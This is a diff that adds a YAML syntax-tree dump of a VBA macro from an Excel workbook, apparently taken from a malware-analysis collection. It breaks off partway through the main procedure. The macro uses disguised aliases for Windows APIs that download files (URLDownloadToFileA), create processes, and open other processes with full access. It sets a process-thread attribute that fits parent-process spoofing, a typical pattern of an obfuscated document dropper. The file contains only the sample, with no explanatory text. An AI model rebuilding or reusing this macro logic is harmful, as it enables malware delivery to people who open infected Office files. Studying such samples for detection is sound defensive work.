@@ -1,0 +1,5061 @@
+case: 35733630b962758efb6fa9665592bac54f3e7af215655291781b0222fbabec22
+modules:
+- path: scripts/xl/vbaProject.bin/Foglio1.cls
+  ast:
+    items:
+    - type: attribute
+      line: 1
+      name: VB_Name
+      value: '"Foglio1"'
+    - type: attribute
+      line: 2
+      name: VB_Base
+      value: '"0{00020820-0000-0000-C000-000000000046}"'
+    - type: attribute
+      line: 3
+      name: VB_GlobalNameSpace
+      value: 'False'
+    - type: attribute
+      line: 4
+      name: VB_Creatable
+      value: 'False'
+    - type: attribute
+      line: 5
+      name: VB_PredeclaredId
+      value: 'True'
+    - type: attribute
+      line: 6
+      name: VB_Exposed
+      value: 'True'
+    - type: attribute
+      line: 7
+      name: VB_TemplateDerived
+      value: 'False'
+    - type: attribute
+      line: 8
+      name: VB_Customizable
+      value: 'True'
+    - type: statement
+      line: 9
+      kind:
+        type: declaration
+        visibility: private
+        keyword: const
+        declarators:
+        - name: NjiKol
+          dimensions: null
+          with_events: false
+          new: false
+          typ: null
+          value:
+            source: '260'
+            kind:
+              type: literal
+              literal: number
+              value: '260'
+    - type: statement
+      line: 10
+      kind:
+        type: conditional_compilation_block
+        condition:
+          source: VBA7 And Win64
+          kind:
+            type: binary
+            operator: And
+            left:
+              source: VBA7
+              kind:
+                type: identifier
+                name: VBA7
+            right:
+              source: Win64
+              kind:
+                type: identifier
+                name: Win64
+        then_branch:
+        - line: 12
+          kind:
+            type: type_block
+            visibility: private
+            name: PROCESS_INFORMATION
+            fields:
+            - name: hProcess
+              dimensions: null
+              with_events: false
+              new: false
+              typ: LongPtr
+              value: null
+            - name: hThread
+              dimensions: null
+              with_events: false
+              new: false
+              typ: LongPtr
+              value: null
+            - name: dwProcessId
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: dwThreadId
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+        - line: 19
+          kind:
+            type: type_block
+            visibility: private
+            name: PROCESSENTRY32
+            fields:
+            - name: dwSize
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: cntUsage
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: th32ProcessID
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: th32DefaultHeapID
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: th32DefaultHeapIDB
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: th32ModuleID
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: cntThreads
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: th32ParentProcessID
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: pcPriClassBase
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: pcPriClassBaseB
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: dwFlags
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: szExeFile
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String * NjiKol
+              value: null
+        - line: 34
+          kind:
+            type: type_block
+            visibility: private
+            name: STARTUP_INFO
+            fields:
+            - name: cb
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: lpReserved
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+            - name: lpDesktop
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+            - name: lpTitle
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+            - name: dwX
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: dwY
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: dwXSize
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: dwYSize
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: dwXCountChars
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: dwYCountChars
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: dwFillAttribute
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: dwFlags
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: wShowWindow
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Integer
+              value: null
+            - name: cbReserved2
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Integer
+              value: null
+            - name: lpReserved2
+              dimensions: null
+              with_events: false
+              new: false
+              typ: LongPtr
+              value: null
+            - name: hStdInput
+              dimensions: null
+              with_events: false
+              new: false
+              typ: LongPtr
+              value: null
+            - name: hStdOutput
+              dimensions: null
+              with_events: false
+              new: false
+              typ: LongPtr
+              value: null
+            - name: hStdError
+              dimensions: null
+              with_events: false
+              new: false
+              typ: LongPtr
+              value: null
+        - line: 56
+          kind:
+            type: declare
+            visibility: private
+            ptr_safe: true
+            kind: function
+            name: Malberto
+            lib: kernel32
+            alias: GetProcessHeap
+            parameters: []
+            return_type: LongPtr
+        - line: 58
+          kind:
+            type: declare
+            visibility: private
+            ptr_safe: true
+            kind: function
+            name: PintoFonto
+            lib: kernel32
+            alias: CreateProcessA
+            parameters:
+            - name: lpApplicationName
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: String
+              default: null
+            - name: lpCommandLine
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: String
+              default: null
+            - name: lpProcessAttributes
+              dimensions: null
+              mode: null
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            - name: lpThreadAttributes
+              dimensions: null
+              mode: null
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            - name: bInheritHandles
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            - name: dwCreationFlags
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            - name: lpEnvironment
+              dimensions: null
+              mode: null
+              optional: false
+              param_array: false
+              typ: Any
+              default: null
+            - name: lpCurrentDriectory
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: String
+              default: null
+            - name: lpStartupInfo
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: LongPtr
+              default: null
+            - name: lpProcessInformation
+              dimensions: null
+              mode: null
+              optional: false
+              param_array: false
+              typ: PROCESS_INFORMATION
+              default: null
+            return_type: Long
+        - line: 71
+          kind:
+            type: type_block
+            visibility: private
+            name: STARTUPINFOEX
+            fields:
+            - name: STARTUPINFO
+              dimensions: null
+              with_events: false
+              new: false
+              typ: STARTUP_INFO
+              value: null
+            - name: lpAttributelist
+              dimensions: null
+              with_events: false
+              new: false
+              typ: LongPtr
+              value: null
+        - line: 76
+          kind:
+            type: declare
+            visibility: private
+            ptr_safe: true
+            kind: function
+            name: Yellomos
+            lib: kernel32.dll
+            alias: OpenProcess
+            parameters:
+            - name: dwAccess
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            - name: fInherit
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Integer
+              default: null
+            - name: hObject
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            return_type: LongPtr
+        - line: 82
+          kind:
+            type: declare
+            visibility: private
+            ptr_safe: true
+            kind: function
+            name: Miuuures
+            lib: kernel32.dll
+            alias: CreateToolhelp32Snapshot
+            parameters:
+            - name: dwFlags
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Integer
+              default: null
+            - name: th32ProcessID
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Integer
+              default: null
+            return_type: Long
+        - line: 88
+          kind:
+            type: declare
+            visibility: private
+            ptr_safe: true
+            kind: function
+            name: NimKioDios
+            lib: urlmon
+            alias: URLDownloadToFileA
+            parameters:
+            - name: pCaller
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            - name: szURL
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: String
+              default: null
+            - name: szFileName
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: String
+              default: null
+            - name: dwReserved
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            - name: lpfnCB
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            return_type: Long
+        - line: 93
+          kind:
+            type: declare
+            visibility: private
+            ptr_safe: true
+            kind: function
+            name: Famifigi
+            lib: kernel32.dll
+            alias: Process32First
+            parameters:
+            - name: hSnapshot
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: LongPtr
+              default: null
+            - name: lppe
+              dimensions: null
+              mode: by_ref
+              optional: false
+              param_array: false
+              typ: PROCESSENTRY32
+              default: null
+            return_type: Long
+        - line: 98
+          kind:
+            type: declare
+            visibility: private
+            ptr_safe: true
+            kind: function
+            name: DEsformio
+            lib: kernel32.dll
+            alias: Process32Next
+            parameters:
+            - name: hSnapshot
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: LongPtr
+              default: null
+            - name: lppe
+              dimensions: null
+              mode: by_ref
+              optional: false
+              param_array: false
+              typ: PROCESSENTRY32
+              default: null
+            return_type: Long
+        - line: 103
+          kind:
+            type: declare
+            visibility: private
+            ptr_safe: true
+            kind: function
+            name: fantomoos
+            lib: kernel32
+            alias: HeapAlloc
+            parameters:
+            - name: hHeap
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: LongPtr
+              default: null
+            - name: dwFlags
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            - name: dwBytes
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            return_type: LongPtr
+        - line: 111
+          kind:
+            type: declare
+            visibility: private
+            ptr_safe: true
+            kind: function
+            name: Constamios
+            lib: kernel32.dll
+            alias: InitializeProcThreadAttributeList
+            parameters:
+            - name: lpAttributelist
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: LongPtr
+              default: null
+            - name: dwAttributeCount
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Integer
+              default: null
+            - name: dwFlags
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Integer
+              default: null
+            - name: lpSize
+              dimensions: null
+              mode: by_ref
+              optional: false
+              param_array: false
+              typ: Integer
+              default: null
+            return_type: Boolean
+        - line: 118
+          kind:
+            type: declare
+            visibility: private
+            ptr_safe: true
+            kind: function
+            name: Tremious
+            lib: kernel32.dll
+            alias: UpdateProcThreadAttribute
+            parameters:
+            - name: lpAttributelist
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: LongPtr
+              default: null
+            - name: dwFlags
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Integer
+              default: null
+            - name: lpAttribute
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            - name: lpValue
+              dimensions: null
+              mode: by_ref
+              optional: false
+              param_array: false
+              typ: LongPtr
+              default: null
+            - name: cbSize
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Integer
+              default: null
+            - name: lpPreviousValue
+              dimensions: null
+              mode: by_ref
+              optional: false
+              param_array: false
+              typ: Integer
+              default: null
+            - name: lpReturnSize
+              dimensions: null
+              mode: by_ref
+              optional: false
+              param_array: false
+              typ: Integer
+              default: null
+            return_type: Boolean
+        else_if_branches: []
+        else_branch:
+        - line: 135
+          kind:
+            type: type_block
+            visibility: private
+            name: PROCESS_INFORMATION
+            fields:
+            - name: hProcess
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: hThread
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: dwProcessId
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: dwThreadId
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+        - line: 144
+          kind:
+            type: type_block
+            visibility: private
+            name: STARTUP_INFO
+            fields:
+            - name: cb
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: lpReserved
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+            - name: lpDesktop
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+            - name: lpTitle
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+            - name: dwX
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: dwY
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: dwXSize
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: dwYSize
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: dwXCountChars
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: dwYCountChars
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: dwFillAttribute
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: dwFlags
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: wShowWindow
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Integer
+              value: null
+            - name: cbReserved2
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Integer
+              value: null
+            - name: lpReserved2
+              dimensions: null
+              with_events: false
+              new: false
+              typ: LongPtr
+              value: null
+            - name: hStdInput
+              dimensions: null
+              with_events: false
+              new: false
+              typ: LongPtr
+              value: null
+            - name: hStdOutput
+              dimensions: null
+              with_events: false
+              new: false
+              typ: LongPtr
+              value: null
+            - name: hStdError
+              dimensions: null
+              with_events: false
+              new: false
+              typ: LongPtr
+              value: null
+        - line: 165
+          kind:
+            type: type_block
+            visibility: private
+            name: PROCESSENTRY32
+            fields:
+            - name: dwSize
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: cntUsage
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: th32ProcessID
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: th32DefaultHeapID
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: th32ModuleID
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: cntThreads
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: th32ParentProcessID
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: pcPriClassBase
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: dwFlags
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+            - name: szExeFile
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String * NjiKol
+              value: null
+        - line: 178
+          kind:
+            type: type_block
+            visibility: private
+            name: STARTUPINFOEX
+            fields:
+            - name: STARTUPINFO
+              dimensions: null
+              with_events: false
+              new: false
+              typ: STARTUP_INFO
+              value: null
+            - name: lpAttributelist
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Long
+              value: null
+        - line: 183
+          kind:
+            type: declare
+            visibility: private
+            ptr_safe: false
+            kind: function
+            name: Malberto
+            lib: kernel32
+            alias: GetProcessHeap
+            parameters: []
+            return_type: Long
+        - line: 188
+          kind:
+            type: declare
+            visibility: private
+            ptr_safe: false
+            kind: function
+            name: Yellomos
+            lib: kernel32.dll
+            alias: OpenProcess
+            parameters:
+            - name: dwAccess
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            - name: fInherit
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Integer
+              default: null
+            - name: hObject
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            return_type: Long
+        - line: 194
+          kind:
+            type: declare
+            visibility: private
+            ptr_safe: false
+            kind: function
+            name: PintoFonto
+            lib: kernel32
+            alias: CreateProcessA
+            parameters:
+            - name: lpApplicationName
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: String
+              default: null
+            - name: lpCommandLine
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: String
+              default: null
+            - name: lpProcessAttributes
+              dimensions: null
+              mode: null
+              optional: false
+              param_array: false
+              typ: Any
+              default: null
+            - name: lpThreadAttributes
+              dimensions: null
+              mode: null
+              optional: false
+              param_array: false
+              typ: Any
+              default: null
+            - name: bInheritHandles
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            - name: dwCreationFlags
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            - name: lpEnvironment
+              dimensions: null
+              mode: null
+              optional: false
+              param_array: false
+              typ: Any
+              default: null
+            - name: lpCurrentDriectory
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: String
+              default: null
+            - name: lpStartupInfo
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            - name: lpProcessInformation
+              dimensions: null
+              mode: null
+              optional: false
+              param_array: false
+              typ: PROCESS_INFORMATION
+              default: null
+            return_type: Long
+        - line: 207
+          kind:
+            type: declare
+            visibility: private
+            ptr_safe: false
+            kind: function
+            name: Miuuures
+            lib: kernel32.dll
+            alias: CreateToolhelp32Snapshot
+            parameters:
+            - name: dwFlags
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Integer
+              default: null
+            - name: th32ProcessID
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Integer
+              default: null
+            return_type: Long
+        - line: 212
+          kind:
+            type: declare
+            visibility: private
+            ptr_safe: false
+            kind: function
+            name: Famifigi
+            lib: kernel32.dll
+            alias: Process32First
+            parameters:
+            - name: hSnapshot
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            - name: lppe
+              dimensions: null
+              mode: by_ref
+              optional: false
+              param_array: false
+              typ: PROCESSENTRY32
+              default: null
+            return_type: Boolean
+        - line: 217
+          kind:
+            type: declare
+            visibility: private
+            ptr_safe: false
+            kind: function
+            name: DEsformio
+            lib: kernel32.dll
+            alias: Process32Next
+            parameters:
+            - name: hSnapshot
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            - name: lppe
+              dimensions: null
+              mode: by_ref
+              optional: false
+              param_array: false
+              typ: PROCESSENTRY32
+              default: null
+            return_type: Boolean
+        - line: 225
+          kind:
+            type: declare
+            visibility: private
+            ptr_safe: false
+            kind: function
+            name: fantomoos
+            lib: kernel32
+            alias: HeapAlloc
+            parameters:
+            - name: hHeap
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            - name: dwFlags
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            - name: dwBytes
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            return_type: Long
+        - line: 230
+          kind:
+            type: declare
+            visibility: private
+            ptr_safe: false
+            kind: function
+            name: NimKioDios
+            lib: urlmon
+            alias: URLDownloadToFileA
+            parameters:
+            - name: pCaller
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            - name: szURL
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: String
+              default: null
+            - name: szFileName
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: String
+              default: null
+            - name: dwReserved
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            - name: lpfnCB
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            return_type: Long
+        - line: 234
+          kind:
+            type: declare
+            visibility: private
+            ptr_safe: false
+            kind: function
+            name: Constamios
+            lib: kernel32
+            alias: InitializeProcThreadAttributeList
+            parameters:
+            - name: lpAttributelist
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            - name: dwAttributeCount
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Integer
+              default: null
+            - name: dwFlags
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Integer
+              default: null
+            - name: lpSize
+              dimensions: null
+              mode: by_ref
+              optional: false
+              param_array: false
+              typ: Integer
+              default: null
+            return_type: Boolean
+        - line: 241
+          kind:
+            type: declare
+            visibility: private
+            ptr_safe: false
+            kind: function
+            name: Tremious
+            lib: kernel32
+            alias: UpdateProcThreadAttribute
+            parameters:
+            - name: lpAttributelist
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            - name: dwFlags
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Integer
+              default: null
+            - name: lpAttribute
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            - name: lpValue
+              dimensions: null
+              mode: by_ref
+              optional: false
+              param_array: false
+              typ: Long
+              default: null
+            - name: cbSize
+              dimensions: null
+              mode: by_val
+              optional: false
+              param_array: false
+              typ: Integer
+              default: null
+            - name: lpPreviousValue
+              dimensions: null
+              mode: by_ref
+              optional: false
+              param_array: false
+              typ: Integer
+              default: null
+            - name: lpReturnSize
+              dimensions: null
+              mode: by_ref
+              optional: false
+              param_array: false
+              typ: Integer
+              default: null
+            return_type: Boolean
+    - type: procedure
+      procedure:
+        line: 254
+        end_line: 285
+        name: eRivooH
+        kind: function
+        visibility: default
+        is_static: false
+        parameters:
+        - name: WT
+          dimensions: null
+          mode: null
+          optional: false
+          param_array: false
+          typ: String
+          default: null
+        return_type: null
+        body:
+        - line: 255
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: fu
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Integer
+              value: null
+        - line: 256
+          kind:
+            type: assignment
+            target:
+              source: fu
+              kind:
+                type: identifier
+                name: fu
+            value:
+              source: '1'
+              kind:
+                type: literal
+                literal: number
+                value: '1'
+            set: false
+            explicit_let: false
+        - line: 257
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: eed
+              dimensions: null
+              with_events: false
+              new: false
+              typ: PROCESS_INFORMATION
+              value: null
+        - line: 258
+          kind:
+            type: conditional_compilation_block
+            condition:
+              source: VBA7 And Win64
+              kind:
+                type: binary
+                operator: And
+                left:
+                  source: VBA7
+                  kind:
+                    type: identifier
+                    name: VBA7
+                right:
+                  source: Win64
+                  kind:
+                    type: identifier
+                    name: Win64
+            then_branch:
+            - line: 259
+              kind:
+                type: declaration
+                visibility: default
+                keyword: dim
+                declarators:
+                - name: fgt
+                  dimensions: null
+                  with_events: false
+                  new: false
+                  typ: LongPtr
+                  value: null
+            else_if_branches: []
+            else_branch:
+            - line: 261
+              kind:
+                type: declaration
+                visibility: default
+                keyword: dim
+                declarators:
+                - name: fgt
+                  dimensions: null
+                  with_events: false
+                  new: false
+                  typ: Long
+                  value: null
+        - line: 264
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: sNull
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 265
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: muj
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Integer
+              value: null
+        - line: 266
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: ribbo
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Integer
+              value: null
+        - line: 267
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: threadAttribSize
+              dimensions: null
+              with_events: false
+              new: false
+              typ: Integer
+              value: null
+        - line: 271
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: aza
+              dimensions: null
+              with_events: false
+              new: false
+              typ: STARTUPINFOEX
+              value: null
+        - line: 273
+          kind:
+            type: assignment
+            target:
+              source: ribbo
+              kind:
+                type: identifier
+                name: ribbo
+            value:
+              source: Constamios(ByVal 0&, fu, 0, threadAttribSize)
+              kind:
+                type: call
+                callee:
+                  source: Constamios
+                  kind:
+                    type: identifier
+                    name: Constamios
+                args:
+                - name: null
+                  value:
+                    source: ByVal 0&
+                    kind:
+                      type: by_val
+                      expression:
+                        source: 0&
+                        kind:
+                          type: literal
+                          literal: number
+                          value: 0&
+                - name: null
+                  value:
+                    source: fu
+                    kind:
+                      type: identifier
+                      name: fu
+                - name: null
+                  value:
+                    source: '0'
+                    kind:
+                      type: literal
+                      literal: number
+                      value: '0'
+                - name: null
+                  value:
+                    source: threadAttribSize
+                    kind:
+                      type: identifier
+                      name: threadAttribSize
+            set: false
+            explicit_let: false
+        - line: 274
+          kind:
+            type: assignment
+            target:
+              source: aza.lpAttributelist
+              kind:
+                type: member
+                target:
+                  source: aza
+                  kind:
+                    type: identifier
+                    name: aza
+                member: lpAttributelist
+            value:
+              source: fantomoos(Malberto(), &H8&, threadAttribSize)
+              kind:
+                type: call
+                callee:
+                  source: fantomoos
+                  kind:
+                    type: identifier
+                    name: fantomoos
+                args:
+                - name: null
+                  value:
+                    source: Malberto()
+                    kind:
+                      type: call
+                      callee:
+                        source: Malberto
+                        kind:
+                          type: identifier
+                          name: Malberto
+                      args: []
+                - name: null
+                  value:
+                    source: '&H8&'
+                    kind:
+                      type: literal
+                      literal: number
+                      value: '&H8&'
+                - name: null
+                  value:
+                    source: threadAttribSize
+                    kind:
+                      type: identifier
+                      name: threadAttribSize
+            set: false
+            explicit_let: false
+        - line: 275
+          kind:
+            type: assignment
+            target:
+              source: ribbo
+              kind:
+                type: identifier
+                name: ribbo
+            value:
+              source: Constamios(aza.lpAttributelist, fu, fu - (7 - 6), threadAttribSize)
+              kind:
+                type: call
+                callee:
+                  source: Constamios
+                  kind:
+                    type: identifier
+                    name: Constamios
+                args:
+                - name: null
+                  value:
+                    source: aza.lpAttributelist
+                    kind:
+                      type: member
+                      target:
+                        source: aza
+                        kind:
+                          type: identifier
+                          name: aza
+                      member: lpAttributelist
+                - name: null
+                  value:
+                    source: fu
+                    kind:
+                      type: identifier
+                      name: fu
+                - name: null
+                  value:
+                    source: fu - (7 - 6)
+                    kind:
+                      type: binary
+                      operator: '-'
+                      left:
+                        source: fu
+                        kind:
+                          type: identifier
+                          name: fu
+                      right:
+                        source: (7 - 6)
+                        kind:
+                          type: parenthesized
+                          expression:
+                            source: 7 - 6
+                            kind:
+                              type: binary
+                              operator: '-'
+                              left:
+                                source: '7'
+                                kind:
+                                  type: literal
+                                  literal: number
+                                  value: '7'
+                              right:
+                                source: '6'
+                                kind:
+                                  type: literal
+                                  literal: number
+                                  value: '6'
+                - name: null
+                  value:
+                    source: threadAttribSize
+                    kind:
+                      type: identifier
+                      name: threadAttribSize
+            set: false
+            explicit_let: false
+        - line: 276
+          kind:
+            type: assignment
+            target:
+              source: muj
+              kind:
+                type: identifier
+                name: muj
+            value:
+              source: Ujgkiow(Trim(HteRommen(3)))
+              kind:
+                type: call
+                callee:
+                  source: Ujgkiow
+                  kind:
+                    type: identifier
+                    name: Ujgkiow
+                args:
+                - name: null
+                  value:
+                    source: Trim(HteRommen(3))
+                    kind:
+                      type: call
+                      callee:
+                        source: Trim
+                        kind:
+                          type: identifier
+                          name: Trim
+                      args:
+                      - name: null
+                        value:
+                          source: HteRommen(3)
+                          kind:
+                            type: call
+                            callee:
+                              source: HteRommen
+                              kind:
+                                type: identifier
+                                name: HteRommen
+                            args:
+                            - name: null
+                              value:
+                                source: '3'
+                                kind:
+                                  type: literal
+                                  literal: number
+                                  value: '3'
+            set: false
+            explicit_let: false
+        - line: 277
+          kind:
+            type: assignment
+            target:
+              source: fgt
+              kind:
+                type: identifier
+                name: fgt
+            value:
+              source: Yellomos(&H1F0FFF, 0, muj)
+              kind:
+                type: call
+                callee:
+                  source: Yellomos
+                  kind:
+                    type: identifier
+                    name: Yellomos
+                args:
+                - name: null
+                  value:
+                    source: '&H1F0FFF'
+                    kind:
+                      type: literal
+                      literal: number
+                      value: '&H1F0FFF'
+                - name: null
+                  value:
+                    source: '0'
+                    kind:
+                      type: literal
+                      literal: number
+                      value: '0'
+                - name: null
+                  value:
+                    source: muj
+                    kind:
+                      type: identifier
+                      name: muj
+            set: false
+            explicit_let: false
+        - line: 279
+          kind:
+            type: assignment
+            target:
+              source: ribbo
+              kind:
+                type: identifier
+                name: ribbo
+            value:
+              source: Tremious(aza.lpAttributelist, 0, &H20000, fgt, Len(fgt), ByVal 0&, ByVal 0&)
+              kind:
+                type: call
+                callee:
+                  source: Tremious
+                  kind:
+                    type: identifier
+                    name: Tremious
+                args:
+                - name: null
+                  value:
+                    source: aza.lpAttributelist
+                    kind:
+                      type: member
+                      target:
+                        source: aza
+                        kind:
+                          type: identifier
+                          name: aza
+                      member: lpAttributelist
+                - name: null
+                  value:
+                    source: '0'
+                    kind:
+                      type: literal
